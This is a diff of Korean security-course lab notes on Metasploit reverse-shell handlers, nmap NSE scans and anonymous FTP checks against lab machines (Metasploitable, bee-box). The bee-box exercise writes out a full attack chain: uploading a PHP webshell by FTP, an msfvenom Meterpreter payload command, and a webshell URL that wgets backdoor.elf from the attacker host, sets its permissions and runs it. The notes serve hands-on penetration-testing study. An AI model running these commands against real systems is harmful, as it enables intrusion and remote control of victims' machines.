+```
+
+- handler 실행<br>
+    ![1797482780631](image/application_security/1797482780631.png)
+- 옵션 보기<br>
+    ![1797482833174](image/application_security/1797482833174.png)
+
+##### 리버스 셸 핸들러의 수신 IP 주소 및 포트 설정 확인
+
+리버스 셸 연결 요청을 수신하는 핸들러의 로컬 IP 주소(LHOST)와 포트 번호(LPORT)가 변경된 화면이다. 이를 통해 7777번 포트를 열었다. `show options` 명령어를 통해 변경 전후의 설정값을 확인할 수 있다.
+
+| 설정 항목 | 변경 전 | 변경 후 |
+| --- | --- | --- |
+| LHOST | 미설정 | 192.168.189.128 |
+| LPORT | 4444 | 7777 |
+
+```bash
+set LHOST 192.168.189.128 #Kali주
+set LPORT 7777
+```
+![1797482931026](image/application_security/1797482931026.png)
+
+**리버스 셸 핸들러의 페이로드 변경 및 설정 확인**
+
+기존의 일반 리버스 셸 페이로드(`generic/shell_reverse_tcp`)가 Linux x86 환경을 지원하는 Meterpreter 리버스 TCP 페이로드로 변경
+
+`show options` 명령어를 통해 페이로드의 종류와 기존에 설정한 네트워크 정보가 유지되고 있음을 확인한다.
+
+![1797483064846](image/application_security/1797483064846.png)
+- 옵션 설정할 때는 제대로 적용이 되었는지 항상 show options로 계속 확인하는 습관을 가지는 것이 좋다.
+
+##### Metasploit의 핸들러가 실행되면서 다음과 같은 메시지가 출력된다.
+
+```
+[*] Started reverse TCP handler on 192.168.38.128:7777
+```
+
+Kali Linux의 IP 주소 `192.168.38.128`과 TCP `7777`번 포트에서 리버스 TCP 연결 요청을 수신하기 위한 핸들러가 정상적으로 시작되었음을 의미한다.
+
+현재는 **연결 대기(LISTEN) 상태**이며, 아직 대상 시스템과의 연결이 수립되거나 Meterpreter 세션이 생성된 상태는 아니다.
+
+##### Metasploit의 핸들러가 실행되면서 다음과 같은 메시지가 출력된다.
+
+```
+[*] Started reverse TCP handler on 192.168.38.128:7777
+```
+
+Kali Linux의 IP 주소 `192.168.38.128`과 TCP `7777`번 포트에서 리버스 TCP 연결 요청을 수신하기 위한 핸들러가 정상적으로 시작되었음을 의미한다.
+
+현재는 **연결 대기(LISTEN) 상태**이며, 아직 대상 시스템과의 연결이 수립되거나 Meterpreter 세션이 생성된 상태는 아니다.
+
+![1797483431699](image/application_security/1797483431699.png)
+- 세션 연결 확인
+
+##### **대상 시스템에서 리버스 셸 페이로드 실행**
+
+즉 **바인드 셸(Bind Shell)을 통해 확보한 대상 시스템의 터미널에서 실행 한다.** 
+- msfconsole 탭에서 `./backdoor.elf` 입력
+
+현재 화면에서는 페이로드 실행이 시도된 것을 확인할 수 있으며, 리버스 TCP 연결 성공 여부와 Meterpreter 세션 생성 여부는 해당 화면만으로 판단할 수 없다.
 - `sysinfo`로 컴퓨터 정보 확인<br>
     ![1797483883872](image/application_security/1797483883872.png)
 - `/etc/passwd` 파일 다운로드<br>
@@ -1674,6 +1960,17 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
         ![1797484177688](image/application_security/1797484177688.png)
 - `exit`하면 세션이 종료된다.<br>
     ![1797484225864](image/application_security/1797484225864.png)
+
+##### 리버스 TCP 연결 수립 및 Meterpreter 세션 생성 확인
+
+기존 바인드 셸에서 페이로드를 실행한 이후, 연결 대기 중이던 MSFConsole의 핸들러가 대상 시스템으로부터 리버스 TCP 연결 요청을 수신하고 Meterpreter 세션을 생성한 화면이다.
+
+| 출력 메시지 | 의미 |
+| --- | --- |
+| `Started reverse TCP handler` | 리버스 TCP 핸들러 실행 및 연결 대기 |
+| `Sending stage (1017704 bytes)` | Meterpreter 실행에 필요한 추가 페이로드 전송 |
+| `Meterpreter session 1 opened` | Meterpreter 1번 세션 생성 완료 |
+| `meterpreter >` | Meterpreter 명령어 입력 대기 상태 |
 
 ## 6. 스캔 결과 상태값 해석
 
@@ -1723,7 +2020,6 @@ ls -al /usr/share/nmap/scripts | grep ftp
 #### 스크립트 실습 
 - metasploitable 취약점 확인<br>
     ![1797484730176](image/application_security/1797484730176.png)
-    - Shell command에 id를 입력하니까 root결과 확인할 수 있다.
 - `ls -al /usr/share/nmap/scripts | grep ftp` 실행<br>
     ![1797485540110](image/application_security/1797485540110.png)
 
@@ -1732,7 +2028,7 @@ ls -al /usr/share/nmap/scripts | grep ftp
 | 옵션 | 설명 |
 | --- | --- |
 | -sC | 기본(default) 카테고리 스크립트를 자동 실행 - `--script=default`와 동일 |
-| --script <filename>|<category>|<directory>/|<expression>[,...] | 특정 스크립트·카테고리·디렉터리를 지정 실행. Boolean 표현식 사용 가능, 이름 지정 시 `*` 와일드카드 사용 가능 |
+| --script \<filename>\|\<category>\|\<directory>/\|\<expression>[,...] | 특정 스크립트·카테고리·디렉터리를 지정 실행. Boolean 표현식 사용 가능, 이름 지정 시 `*` 와일드카드 사용 가능 |
 | --script-updatedb | 스크립트 디렉터리 변경사항을 `script.db`에 반영 |
 
 - -script 표현식 예시
@@ -1824,88 +2120,136 @@ ls -al /usr/share/nmap/scripts | grep ftp
     ![1797485922688](image/application_security/1797485922688.png)<br>
 - version 확인
     ![1797486008789](image/application_security/1797486008789.png)
-- ftp-anon 확인
+- **vsftpd 취약점 스크립트 NSE 실행**<br>
+    ![1797528738794](image/application_security/1797528738794.png)
+- FTP 익명 로그인 가능 여부 확인 NSE 스크립트: `ftp-anon` 확인
     ![1797486132778](image/application_security/1797486132778.png)
-- ftp metasploitable_ip_address<br>
+- FTP 익명 로그인<br>
     ![1797486282810](image/application_security/1797486282810.png)
     - id: anonymous
     - pw: 아무거나 입력
-- dir 조회<br>
-    ![1797486635919](image/application_security/1797486635919.png)
 - 새로운 탭에서 파일 생성하기<br>
     ![1797486413181](image/application_security/1797486413181.png)
-- 파일 업로드하기<br>
-    ![1797486516313](image/application_security/1797486516313.png)
+- dir 조회<br>
+    ![1797486635919](image/application_security/1797486635919.png)
+- put 파일 업로드<br>
+    ![1797530010855](image/application_security/1797530010855.png)
     - 익명 권한에서는 파일을 업로드할 수 없는 것을 알 수 있다.
-- 파일 읽기<br>
-    ![1797486569147](image/application_security/1797486569147.png)
+- get 파일 읽기<br>
+    ![1797530049803](image/application_security/1797530049803.png)
     - 파일 읽는 권한이 없다. 
-    - anonymous 계정으로 로그인은 가능하지만 실제 파일을 읽고 쓰기는 불가능하다.
+    - anonymous 계정으로 **익명 로그인은 가능하지만 실제 파일을 읽고 쓰기는 불가능하다**.
 
 ### 연습문제
 
 - 대상: bee-box
 - nmap을 가지고 정보 수집, FTP 서비스 점검
-    1. bee-box 대상으로 포트 스캔
-        - 어떤 포트가 열려 있는지?<br>
-        ![1797487245145](image/application_security/1797487245145.png)
-        - 각 포트에 어떤 서비스가 동작중인지? (FTP 기준)
-            ![1797487934303](image/application_security/1797487934303.png)
-            - ProFTPD 1.3.1 버전을 이용하고 있다.
-    2. FTP 서비스에서 알려진 취약점이 있는지
-        - Searchsploit<br>
-            - 1.3.1로 검색된 것은 나오지 않는다. <br>
-                ![1797487992804](image/application_security/1797487992804.png)
-            - 범위를 넓혀서 검색한다.
-                ![1797488035332](image/application_security/1797488035332.png)
-                - 1.3.1로는 할만한 게 Remote Command Execution 밖에 없다.
-            - OpenSSH<br>
-                ![1797487802364](image/application_security/1797487802364.png)
-        - NSE
-            - anonymous login이 가능하다.<br>
-                ![1797488185337](image/application_security/1797488185337.png)
-            - 취약점 검색<br>
-                ![1797488318835](image/application_security/1797488318835.png)
-    3. FTP 서비스에 익명으로 로그인이 가능한지.?<br>
-        ![1797489718278](image/application_security/1797489718278.png)
-        - 파일 확인<br>
-            ![1797489758933](image/application_security/1797489758933.png)
-        - 파일 가져오기<br>![1797489786090](image/application_security/1797489786090.png)
-            - `open Iron_Man.pdf` 확인
+#### 1. bee-box 대상으로 포트 스캔
+- 어떤 포트가 열려 있는지?<br>
+![1797487245145](image/application_security/1797487245145.png)
+- 각 포트에 어떤 서비스가 동작중인지? (FTP 기준)
+    ![1797487934303](image/application_security/1797487934303.png)
+    - ProFTPD 1.3.1 버전을 이용하고 있다.
+#### 2. FTP 서비스에서 알려진 취약점이 있는지
+- Searchsploit<br>
+    - `proftpd 1.3.1`로 검색된 것은 나오지 않는다. <br>
+        ![1797487992804](image/application_security/1797487992804.png)
+    - `proftpd 1.3`으로 범위를 넓혀서 검색한다.
+        ![1797488035332](image/application_security/1797488035332.png)
+        - 1.3.1로는 할만한 게 Remote Command Execution 밖에 없다.
+- NSE
+    - anonymous login이 가능하다.<br>
+        ![1797488185337](image/application_security/1797488185337.png)
+    - 취약점 검색<br>
+        ![1797488318835](image/application_security/1797488318835.png)
+#### 3. FTP 서비스에 익명으로 로그인이 가능한지.?<br>
 
-            - ftp가 document에 연결된 것을 확인할 수 있다.
-    4. 익명 로그인이 가능하다면 읽고 쓰기가 가능한지.
-        - 읽을 때는 GET
-        - 쓸 때는 PUT
-        - 파일 업로드 가능하다.
-        - webshell 확인<br>
-            ![1797490198814](image/application_security/1797490198814.png)
-            - 업로드 된 것 확인<br>
-                ![1797490478029](image/application_security/1797490478029.png)
-            - 클릭하면 실행된다.
-            - 192.168.189.130/bWAPP/documents/shell.php?cmd=id 입력<br>
-                ![1797490628533](image/application_security/1797490628533.png)
-                - 시스템 침투
-            - 상위 디렉토리로 이동
-                - 입력하기 불편하다.<br>
-                    ![1797490795170](image/application_security/1797490795170.png)
-        - backdoor.elf 실행<br>
-            ![1797490994956](image/application_security/1797490994956.png)
-        - 웹 서버 실행<br>
-            ![1797491021954](image/application_security/1797491021954.png)
-        - 핸들러 실행
-            ![1797491142715](image/application_security/1797491142715.png)
-        - 192.168.189.130/bWAPP/documents/shell.php?cmd=명령어
-            - 명령어에 아래의 명령을 한 번에 붙여서 입력해야 한다.
-            1. 비박스에 backdoor.elf파일을 /tmp 디렉토리에 다운로드하는 명령어.
-            2. 실행권한 설정
-                - chmod 777/tmp/backdoor.elf
-            3. 실행
-                - ./backdoor.elf
-            - 결과: `http://비박스아이피주소/bWAPP/documents/shell.php?cmd=wget%20http://칼리리눅스아이피주소:8000/backdoor.elf%20-O%20/tmp/backdoor.elf;chmod%20777%20/tmp/backdoor.elf;/tmp/backdoor.elf`<br>
-                ![1797491891000](image/application_security/1797491891000.png)
-                - sysinfo 확인<br>
-                    ![1797491924681](image/application_security/1797491924681.png)
+- ftp에 익명 로그인<br>
+    ![1797489718278](image/application_security/1797489718278.png)
+
+#### 4. 익명 로그인이 가능하다면 읽고 쓰기가 가능한지.
+
+- 파일 확인<br>
+    ![1797489758933](image/application_security/1797489758933.png)
+- 파일 가져오기<br>
+    ![1797489786090](image/application_security/1797489786090.png)
+    - `open Iron_Man.pdf` 확인
+- 파일 업로드하기<br>
+    ![1797531081341](image/application_security/1797531081341.png)
+    - `192.168.189.130/bWAPP/documents/`에 들어가서 확인하기<br>
+    ![1797531134485](image/application_security/1797531134485.png)
+
+공격자 PC (Firefox)                    beebox (192.168.189.130)
+      │                                        │
+      │  1. FTP로 shell.php 업로드             │
+      │ ──────────────────────────────────────>│
+      │                                        │  /bWAPP/documents/shell.php 저장
+      │                                        │
+      │  2. 브라우저로 접근                     │
+      │  GET /bWAPP/documents/shell.php?cmd=id │
+      │ ──────────────────────────────────────>│
+      │                                        │  PHP가 id 명령 실행
+      │  3. 결과 반환                           │
+      │ <──────────────────────────────────────│
+      │  "www-data"                            │
+
+#### webshell 업로드하기
+
+```
+[준비: Kali에서 미리 켜둠]
+┌─ 웹 서버(8000)  ── backdoor.elf 나눠줄 창구
+└─ 핸들러(7777)   ── 백도어 연결 받을 대기자
+
+[웹셸에 cmd= 명령 주입]
+        │
+        ▼
+피해자: wget으로 backdoor.elf 다운로드 ──▶ 웹 서버(8000)에 접속
+        │
+        ▼
+피해자: chmod 777 → 실행 권한 부여
+        │
+        ▼
+피해자: ./backdoor.elf 실행
+        │
+        ▼ (reverse_tcp: 피해자가 거꾸로 접속)
+피해자 ──────────────────────▶ 핸들러(7777)
+        │
+        ▼
+meterpreter 세션 열림 → Kali가 피해자 조종 (sysinfo 등)
+```
+
+![1797490198814](image/application_security/1797490198814.png)
+- 업로드 하기<br>
+    ![1797531558608](image/application_security/1797531558608.png)
+- 업로드 된 것 확인<br>
+    ![1797531598429](image/application_security/1797531598429.png)
+- 클릭하면 실행된다.
+- 192.168.189.130/bWAPP/documents/shell.php?cmd=id 입력<br>
+    ![1797490628533](image/application_security/1797490628533.png)
+    - 시스템 침투
+- 상위 디렉토리로 이동하기 위해 입력하는 것이 불편하다.<br>
+    ![1797490795170](image/application_security/1797490795170.png)
+- MSFvenom으로 페이로드 파일(`backdoor.elf`) 생성<br>
+    - 명령: 
+        ```bash
+        sudo msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=kali_ip LPORT=7777 -f elf > backdoor.elf
+        ```
+    ![1797490994956](image/application_security/1797490994956.png)
+- 웹 서버 실행<br>
+    ![1797491021954](image/application_security/1797491021954.png)
+- 핸들러 실행
+    ![1797491142715](image/application_security/1797491142715.png)
+- 192.168.189.130/bWAPP/documents/shell.php?cmd=명령어
+    - 명령어에 아래의 명령을 한 번에 붙여서 입력해야 한다.
+    1. 비박스에 backdoor.elf파일을 /tmp 디렉토리에 다운로드하는 명령어.
+    2. 실행권한 설정
+        - chmod 777/tmp/backdoor.elf
+    3. 실행
+        - ./backdoor.elf
+    - 결과: `http://비박스아이피주소/bWAPP/documents/shell.php?cmd=wget%20http://칼리리눅스아이피주소:8000/backdoor.elf%20-O%20/tmp/backdoor.elf;chmod%20777%20/tmp/backdoor.elf;/tmp/backdoor.elf`<br>
+        ![1797491891000](image/application_security/1797491891000.png)
+        - sysinfo 확인<br>
+            ![1797491924681](image/application_security/1797491924681.png)
 
 # 🖥️ **웹 서비스 이해**
 
@@ -2136,7 +2480,7 @@ ls -al /usr/share/nmap/scripts | grep ftp
 
 ## Burp Suit 실습
 
-1. kali-linux에서 실행
+1. Kali Linux에서 실행
     - Burp > Settings
         - User interface > Display > Font size 수정, Message editor > Font size 수정
     - Proxy > Open browser 는 임시로 사용해야 한다.
